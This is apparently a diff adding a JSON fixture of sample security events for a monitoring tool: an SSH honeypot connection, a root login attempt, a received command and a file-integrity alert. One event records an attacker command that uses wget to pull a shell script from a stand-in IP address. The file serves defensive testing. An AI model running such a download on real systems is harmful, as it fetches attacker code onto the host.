@@ -1,0 +1,46 @@
+[
+  {
+    "id": "0b6f6f1e-2d1a-4c3b-8e7f-1a2b3c4d5e01",
+    "agent_id": "honeypot-01",
+    "type": "honeypot.connection",
+    "severity": "low",
+    "source": "honeypot:ssh",
+    "occurred_at": "2026-12-20T08:00:01Z",
+    "summary": "TCP connection to fake SSH service",
+    "attributes": { "remote_ip": "172.28.0.5", "remote_port": "51544", "local_port": "2222" }
+  },
+  {
+    "id": "0b6f6f1e-2d1a-4c3b-8e7f-1a2b3c4d5e02",
+    "agent_id": "honeypot-01",
+    "type": "honeypot.auth_attempt",
+    "severity": "medium",
+    "source": "honeypot:ssh",
+    "occurred_at": "2026-12-20T08:00:03Z",
+    "summary": "login attempt user=root",
+    "attributes": { "remote_ip": "172.28.0.5", "username": "root", "password_len": "6" }
+  },
+  {
+    "id": "0b6f6f1e-2d1a-4c3b-8e7f-1a2b3c4d5e03",
+    "agent_id": "honeypot-01",
+    "type": "honeypot.command",
+    "severity": "high",
+    "source": "honeypot:ssh",
+    "occurred_at": "2026-12-20T08:00:09Z",
+    "summary": "command received: wget http://203.0.113.10/x.sh",
+    "attributes": { "remote_ip": "172.28.0.5", "command": "wget http://203.0.113.10/x.sh" }
+  },
+  {
+    "id": "0b6f6f1e-2d1a-4c3b-8e7f-1a2b3c4d5e04",
+    "agent_id": "fim-01",
+    "type": "file.modified",
+    "severity": "high",
+    "source": "fim:watched/config.yml",
+    "occurred_at": "2026-12-20T08:00:15Z",
+    "summary": "watched file content changed from baseline",
+    "attributes": {
+      "path": "watched/config.yml",
+      "baseline_sha256": "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+      "current_sha256": "60303ae22b998861bce3b28f33eec1be758a213c86c93c076dbe9f558c11c752"
+    }
+  }
+]
